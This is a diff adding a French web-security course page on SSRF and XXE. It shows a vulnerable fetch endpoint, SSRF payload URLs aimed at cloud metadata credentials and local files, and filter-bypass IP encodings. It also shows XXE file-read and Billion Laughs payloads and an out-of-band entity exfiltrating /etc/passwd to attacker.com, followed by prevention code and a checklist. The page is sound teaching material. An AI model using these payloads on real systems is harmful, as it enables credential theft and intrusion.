@@ -1,0 +1,215 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8">
+  <meta name="referrer" content="no-referrer">
+  <meta http-equiv="X-Content-Type-Options" content="nosniff">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self' 'unsafe-inline' https://cdnjs.cloudflare.com https://cdn.tailwindcss.com https://cdn.jsdelivr.net https://unpkg.com; style-src 'self' 'unsafe-inline' https://fonts.googleapis.com https://cdnjs.cloudflare.com https://cdn.jsdelivr.net; img-src 'self' data: blob:; font-src 'self' https://fonts.gstatic.com https://fonts.googleapis.com; connect-src 'self' http://localhost:4000 https://api.alaaelhussein.fr; object-src 'none'; base-uri 'self';">
+  <title>S05 — SSRF & XXE | Formation Sécurité Web</title>
+  <link rel="stylesheet" href="../shared.css">
+</head>
+<body>
+<header class="site-header">
+  <span class="header-title">🛡️ Sécurité Web</span>
+  <span class="header-sub">S05 — SSRF & XXE</span>
+  <a class="back-link" href="../index.html">← Modules</a>
+</header>
+<div class="layout">
+  <nav class="sidebar">
+    <div class="sidebar-title">S05 — SSRF & XXE</div>
+    <a href="#s1" class="nav-link">1. SSRF — Principe</a>
+    <a href="#s2" class="nav-link">2. Techniques SSRF</a>
+    <a href="#s3" class="nav-link">3. XXE — XML Injection</a>
+    <a href="#s4" class="nav-link">4. Techniques XXE</a>
+    <a href="#s5" class="nav-link">5. Prévention</a>
+    <a href="exercices.html" class="nav-link" style="margin-top:1rem;color:var(--sec)">→ Exercices</a>
+    <a href="mini-projet/index.html" class="nav-link" style="color:var(--yellow)">→ Mini-projet</a>
+    <a href="../quiz/quiz.html?module=S05" class="nav-link" style="color:var(--purple)">→ QCM S05</a>
+  </nav>
+  <main class="content">
+
+    <section id="s1" class="section reveal">
+      <div style="font-size:0.72rem;font-weight:700;letter-spacing:2px;text-transform:uppercase;color:var(--sec);margin-bottom:0.5rem">MODULE S05</div>
+      <h1>SSRF & XXE — Requêtes Forgées</h1>
+      <p>SSRF (Server-Side Request Forgery) est classé A10 dans l'OWASP 2021 — une nouvelle catégorie. L'attaquant force le serveur à faire des requêtes vers des ressources internes inaccessibles depuis l'extérieur.</p>
+
+      <h2>1. SSRF — Server-Side Request Forgery</h2>
+      <p>Quand une application accepte une URL fournie par l'utilisateur et fait une requête vers cette URL, un attaquant peut pointer vers des ressources internes.</p>
+
+      <pre><code><span class="cm">// Application vulnérable — générateur de preview</span>
+app.post(<span class="str">'/preview'</span>, async (req, res) => {
+  <span class="kw">const</span> response = await fetch(req.body.url);  <span class="cm">// ← URL non validée !</span>
+  res.send(response.text());
+});
+
+<span class="cm">// Requête légitime</span>
+{ "url": "https://example.com/image.png" }
+
+<span class="cm">// Requête malveillante — métadonnées AWS</span>
+{ "url": "<span class="sec-danger">http://169.254.169.254/latest/meta-data/iam/security-credentials/role</span>" }
+<span class="cm">// → Retourne les AWS credentials IAM !</span></code></pre>
+
+      <div class="warn">
+        <strong>⚠️ 169.254.169.254 :</strong> L'IP <code>169.254.169.254</code> est l'endpoint des métadonnées d'instance cloud (AWS, GCP, Azure). Accessible uniquement depuis le serveur lui-même. Une SSRF peut retourner les tokens d'accès, les credentials IAM, les clés SSH.
+      </div>
+    </section>
+
+    <section id="s2" class="section reveal">
+      <h2>2. Techniques SSRF & contournements</h2>
+
+      <h3>Targets classiques</h3>
+      <pre><code><span class="cm">// Métadonnées cloud</span>
+<span class="sec-payload">http://169.254.169.254/latest/meta-data/</span>          <span class="cm">AWS</span>
+<span class="sec-payload">http://metadata.google.internal/computeMetadata/v1/</span>  <span class="cm">GCP</span>
+<span class="sec-payload">http://169.254.169.254/metadata/instance</span>           <span class="cm">Azure</span>
+
+<span class="cm">// Services internes</span>
+<span class="sec-payload">http://localhost:8080/admin</span>           <span class="cm">Panel admin local</span>
+<span class="sec-payload">http://10.0.0.1:6379/</span>                <span class="cm">Redis (pas de auth)</span>
+<span class="sec-payload">http://internal.corp.com/secret-api</span>   <span class="cm">API interne</span>
+
+<span class="cm">// Lecture de fichiers (file://)</span>
+<span class="sec-payload">file:///etc/passwd</span>
+<span class="sec-payload">file:///etc/shadow</span>
+<span class="sec-payload">file:///proc/self/environ</span>             <span class="cm">Variables d'environnement</span></code></pre>
+
+      <h3>Contournements de filtres</h3>
+      <pre><code><span class="cm">// Filtre bloque 169.254.169.254 → alternatives</span>
+<span class="sec-payload">http://0251.0376.0251.0376/</span>         <span class="cm">Octal</span>
+<span class="sec-payload">http://2852039166/</span>                   <span class="cm">Entier décimal</span>
+<span class="sec-payload">http://0xa9fea9fe/</span>                   <span class="cm">Hexadécimal</span>
+<span class="sec-payload">http://[::ffff:169.254.169.254]/</span>     <span class="cm">IPv6</span>
+
+<span class="cm">// Redirections DNS</span>
+<span class="sec-payload">http://metadata.attacker.com/</span>  <span class="cm">→ Résout vers 169.254.169.254</span>
+
+<span class="cm">// Protocoles alternatifs</span>
+<span class="sec-payload">dict://localhost:6379/INFO</span>      <span class="cm">Redis via dict://</span>
+<span class="sec-payload">gopher://localhost:25/_EHLO</span>     <span class="cm">SMTP via gopher://</span></code></pre>
+    </section>
+
+    <section id="s3" class="section reveal">
+      <h2>3. XXE — XML External Entity</h2>
+      <p>XXE est une vulnérabilité d'injection XML. Quand un parseur XML accepte des entités externes définies par l'utilisateur, un attaquant peut lire des fichiers locaux ou déclencher des requêtes réseau.</p>
+
+      <h3>XXE basique — lecture de fichier</h3>
+      <pre><code><span class="cm">&lt;!-- Payload XML malveillant --&gt;</span>
+&lt;?xml version="1.0" encoding="UTF-8"?&gt;
+<span class="sec-danger">&lt;!DOCTYPE foo [
+  &lt;!ENTITY xxe SYSTEM "file:///etc/passwd"&gt;
+]&gt;</span>
+&lt;root&gt;
+  &lt;data&gt;<span class="sec-danger">&amp;xxe;</span>&lt;/data&gt;
+&lt;/root&gt;
+
+<span class="cm">&lt;!-- La valeur de &amp;xxe; est substituée par le contenu du fichier --&gt;
+&lt;!-- Réponse serveur : root:x:0:0:root:/root:/bin/bash... --&gt;</span></code></pre>
+
+      <h3>XXE SSRF — requête réseau</h3>
+      <pre><code><span class="cm">&lt;!-- XXE pour SSRF vers service interne --&gt;</span>
+<span class="sec-danger">&lt;!DOCTYPE foo [
+  &lt;!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/"&gt;
+]&gt;</span>
+&lt;data&gt;<span class="sec-danger">&amp;xxe;</span>&lt;/data&gt;
+
+<span class="cm">&lt;!-- Billion Laughs — DoS par entités imbriquées --&gt;</span>
+&lt;!DOCTYPE bomb [
+  &lt;!ENTITY a "LOL"&gt;
+  &lt;!ENTITY b "&amp;a;&amp;a;&amp;a;&amp;a;&amp;a;&amp;a;&amp;a;&amp;a;&amp;a;&amp;a;"&gt;
+  &lt;!ENTITY c "&amp;b;&amp;b;&amp;b;&amp;b;&amp;b;&amp;b;&amp;b;&amp;b;&amp;b;&amp;b;"&gt;
+  <span class="cm">&lt;!-- 10^9 substitutions → crash serveur ! --&gt;</span>
+]&gt;</code></pre>
+    </section>
+
+    <section id="s4" class="section reveal">
+      <h2>4. Détection XXE — Blind</h2>
+
+      <h3>XXE Blind — via DNS</h3>
+      <pre><code><span class="cm">&lt;!-- Pas de résultat visible → utiliser une entité out-of-band --&gt;</span>
+<span class="sec-danger">&lt;!DOCTYPE foo [
+  &lt;!ENTITY % xxe SYSTEM "http://attacker.com/collect"&gt;
+  %xxe;
+]&gt;</span>
+
+<span class="cm">&lt;!-- Le serveur fait une requête DNS vers attacker.com
+     → confirme la vulnérabilité sans voir le résultat --&gt;</span>
+
+<span class="cm">&lt;!-- Exfiltration avec paramètre entity --&gt;</span>
+<span class="sec-danger">&lt;!ENTITY % passwd SYSTEM "file:///etc/passwd"&gt;
+&lt;!ENTITY % wrapper "&lt;!ENTITY &#x25; send SYSTEM 'http://attacker.com/?data=%passwd;'&gt;"&gt;</span></code></pre>
+
+      <div class="info">
+        <strong>💡 Burp Collaborator :</strong> Outil intégré à Burp Suite qui permet de détecter les XXE et SSRF blind. Il génère des domaines uniques et log toutes les requêtes entrantes (DNS, HTTP).
+      </div>
+    </section>
+
+    <section id="s5" class="section reveal">
+      <h2>5. Prévention SSRF & XXE</h2>
+
+      <h3>Prévention SSRF</h3>
+      <pre><code><span class="cm">// Allowlist d'URLs ou domaines autorisés</span>
+<span class="kw">const</span> ALLOWED_HOSTS = [<span class="str">'api.trusted.com'</span>, <span class="str">'cdn.myapp.com'</span>];
+
+<span class="kw">function</span> validateUrl(url) {
+  <span class="kw">try</span> {
+    <span class="kw">const</span> parsed = <span class="kw">new</span> URL(url);
+    <span class="kw">if</span> (!ALLOWED_HOSTS.includes(parsed.hostname)) {
+      <span class="kw">throw new</span> Error(<span class="str">'URL non autorisée'</span>);
+    }
+    <span class="kw">if</span> (!['https:','http:'].includes(parsed.protocol)) {
+      <span class="kw">throw new</span> Error(<span class="str">'Protocole non autorisé'</span>);
+    }
+    <span class="kw">return</span> parsed;
+  } <span class="kw">catch</span> (e) {
+    <span class="kw">throw new</span> Error(<span class="str">'URL invalide'</span>);
+  }
+}
+
+<span class="cm">// Bloquer les IPs internes</span>
+<span class="sec-safe">const dns = require('dns').promises;
+const { address } = await dns.lookup(hostname);
+if (isPrivateIP(address)) throw new Error('IP privée interdite');</span></code></pre>
+
+      <h3>Prévention XXE</h3>
+      <pre><code><span class="cm">// Désactiver les entités externes dans le parseur XML</span>
+
+<span class="cm">// Node.js — libxmljs</span>
+<span class="sec-safe">parseXml(input, {
+  noent: false,     // Désactive les entités
+  nonet: true,      // Désactive les accès réseau
+  recover: false,
+});</span>
+
+<span class="cm">// PHP</span>
+<span class="sec-safe">libxml_disable_entity_loader(true);</span>
+
+<span class="cm">// Java — JAXP</span>
+<span class="sec-safe">factory.setFeature("http://apache.org/xml/features/disallow-doctype-decl", true);</span>
+
+<span class="cm">// Alternative : remplacer XML par JSON quand c'est possible</span></code></pre>
+
+      <h3>Checklist</h3>
+      <ul>
+        <li><strong>SSRF :</strong> Allowlist stricte des URLs/domaines autorisés</li>
+        <li><strong>SSRF :</strong> Bloquer les IPs RFC1918 (10.x, 172.16.x, 192.168.x, 169.254.x)</li>
+        <li><strong>SSRF :</strong> Désactiver les protocoles dangereux (file://, dict://, gopher://)</li>
+        <li><strong>XXE :</strong> Désactiver les entités externes dans tout parseur XML</li>
+        <li><strong>XXE :</strong> Préférer JSON à XML quand possible</li>
+        <li><strong>XXE :</strong> Utiliser des bibliothèques XML maintenues et à jour</li>
+        <li>AWS IMDSv2 pour les métadonnées (token requis, limite SSRF)</li>
+      </ul>
+
+      <div style="display:flex;gap:0.7rem;flex-wrap:wrap;margin-top:1.5rem">
+        <a href="exercices.html" class="btn btn-sec">→ Exercices</a>
+        <a href="mini-projet/index.html" class="btn btn-primary">🌐 URL Validator</a>
+        <a href="../quiz/quiz.html?module=S05" class="btn btn-blue">📝 QCM S05</a>
+      </div>
+    </section>
+
+  </main>
+</div>
+<footer class="site-footer">Formation Sécurité Web · S05 — SSRF & XXE</footer>
+<script src="../shared.js" defer></script>
+</body>
+</html>
